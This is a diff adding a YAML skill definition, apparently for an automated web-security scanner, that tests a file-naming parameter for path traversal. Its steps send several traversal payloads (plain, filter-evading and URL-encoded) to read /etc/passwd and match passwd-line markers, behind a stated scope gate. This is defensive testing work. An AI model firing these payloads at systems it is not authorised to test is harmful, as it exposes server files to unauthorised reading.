@@ -1,0 +1,62 @@
+# A skill that runs: path traversal reconnaissance, as steps and a proof it can fail.
+#
+# The technique: a parameter that names a file, asked for a file the server's own system holds -
+# /etc/passwd - at the depths a vulnerable normaliser lets through. A response carrying the
+# passwd line shapes is the record; the finding quotes the line. Nothing here writes, and the
+# depth ladder exists so one filter that strips one depth is not mistaken for safety.
+#
+# Every request goes through the signed scope gate. A target that refuses the shapes with the same
+# answer the baseline gives raises nothing, which is the honest outcome.
+
+name: path-traversal
+version: 1
+domain: web
+description: >
+  Ask one file-naming parameter for /etc/passwd at the depths a weak normaliser lets through and
+  read whether the passwd line shape comes back.
+
+inputs:
+  - name: target
+    kind: url
+    required: true
+    help: the endpoint to probe, for example https://host/download
+  - name: param
+    kind: name
+    required: false
+    default: file
+    help: the parameter that names a file, for example file
+
+steps:
+  - id: baseline
+    tool: http
+    args: {url: "{target}?{param}=readme.txt"}
+  - id: depth-two
+    tool: http
+    args: {url: "{target}?{param}=../../etc/passwd"}
+  - id: depth-three
+    tool: http
+    args: {url: "{target}?{param}=../../../etc/passwd"}
+  - id: stripped
+    tool: http
+    args: {url: "{target}?{param}=....//....//etc/passwd"}
+  - id: encoded
+    tool: http
+    args: {url: "{target}?{param}=%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd"}
+
+proof: {kind: records, record_kind: http, min: 2}
+allowed_tools: [http]
+
+rule:
+  kind: body_marker
+  baseline: baseline
+  severity: high
+  markers:
+    - "root:x:0:0"
+    - "root:*:0:0"
+    - "daemon:x:"
+
+notes: >
+  The marker is the passwd file's own line shape, which the server either serves or does not. The
+  baseline carries a plain filename so a page that happens to discuss /etc/passwd in prose is not
+  the request's doing - the rule skips the baseline's body, and a prose mention would have been
+  there too. The encoded step exists because some filters decode once and normalise once.
